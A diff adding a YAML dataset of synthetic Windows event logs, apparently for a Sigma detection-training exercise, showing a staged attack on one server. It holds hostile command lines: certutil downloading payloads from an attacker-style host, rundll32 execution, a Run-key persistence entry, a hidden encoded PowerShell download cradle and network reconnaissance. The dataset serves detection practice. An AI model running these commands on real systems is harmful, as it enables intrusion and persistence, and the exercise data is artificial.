@@ -1,0 +1,126 @@
+# Ataque 018: certutil -urlcache descarga binarios (spec B6 §7 — sección Práctica Sigma)
+#
+# 🔒 Dataset de la pista Sigma. Lo lee el motor, no la consola.
+# Formato: events.yaml (cadena) + noise.yaml (ruido del escenario,
+# vacío acá). Los FP se miden contra sigma-datasets/benign-*.
+#
+# Anti-spoiler: host, usuario, artefactos e ids propios — nada de
+# datos de SC-001 ni de ningún otro escenario del camino.
+- id: ax-018-e01
+  ts: '2026-05-06T02:11:03Z'
+  type: process_creation
+  host: SRV-REPORT-02
+  user: ACME\svc_report
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5100
+  process:
+    image: C:\Windows\System32\certutil.exe
+    pid: 5210
+    cmdline: certutil.exe -urlcache -f -split https://sw-updates-check.net/bin/agent.dat C:\ProgramData\sw\agent.dat
+  integrity: Medium
+- id: ax-018-e02
+  ts: '2026-05-06T02:11:06Z'
+  type: file_create
+  host: SRV-REPORT-02
+  user: ACME\svc_report
+  process:
+    image: C:\Windows\System32\certutil.exe
+    pid: 5210
+  file:
+    path: C:\ProgramData\sw\agent.dat
+    name: agent.dat
+  hashes:
+    sha256: 5d1f8e3a7c92b406e1f7a25c83d6b904e7f2a1c5d8b36094f7e2a1c5d8b36094
+- id: ax-018-e03
+  ts: '2026-05-06T02:11:12Z'
+  type: process_creation
+  host: SRV-REPORT-02
+  user: ACME\svc_report
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5100
+  process:
+    image: C:\Windows\System32\certutil.exe
+    pid: 5266
+    cmdline: certutil.exe -urlcache -f -split https://sw-updates-check.net/bin/agent64.dat C:\ProgramData\sw\agent64.dat
+  integrity: Medium
+- id: ax-018-e04
+  ts: '2026-05-06T02:11:15Z'
+  type: file_create
+  host: SRV-REPORT-02
+  user: ACME\svc_report
+  process:
+    image: C:\Windows\System32\certutil.exe
+    pid: 5266
+  file:
+    path: C:\ProgramData\sw\agent64.dat
+    name: agent64.dat
+  hashes:
+    sha256: 7c3e9a15f2b6d804a1c7e53b9d2f6084a1c7e53b9d2f6084a1c7e53b9d2f6084
+- id: ax-018-e05
+  ts: '2026-05-06T02:11:31Z'
+  type: process_creation
+  host: SRV-REPORT-02
+  user: ACME\svc_report
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5100
+  process:
+    image: C:\Windows\System32\rundll32.exe
+    pid: 5330
+    cmdline: rundll32.exe C:\ProgramData\sw\agent64.dat,Start
+  integrity: Medium
+- id: ax-018-e06
+  ts: '2026-05-06T02:11:35Z'
+  type: network_connection
+  host: SRV-REPORT-02
+  user: ACME\svc_report
+  process:
+    image: C:\ProgramData\sw\agent64.dat
+    pid: 5330
+  dst:
+    ip: 91.219.236.17
+    port: 443
+    hostname: sw-updates-check.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 3072
+- id: ax-018-e07
+  ts: '2026-05-06T02:12:04Z'
+  type: registry_set
+  host: SRV-REPORT-02
+  user: ACME\svc_report
+  process:
+    image: C:\Windows\System32\rundll32.exe
+    pid: 5330
+  registry:
+    key: HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+    value: SWUpdate
+    data: C:\ProgramData\sw\agent64.dat
+- id: ax-018-e08
+  ts: '2026-05-06T02:12:47Z'
+  type: process_creation
+  host: SRV-REPORT-02
+  user: ACME\svc_report
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5100
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 5412
+    cmdline: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA
+  integrity: Medium
+- id: ax-018-e09
+  ts: '2026-05-06T02:13:10Z'
+  type: process_creation
+  host: SRV-REPORT-02
+  user: ACME\svc_report
+  parent:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 5412
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5470
+    cmdline: cmd.exe /c net view \\91.219.236.17 /all
+  integrity: Medium
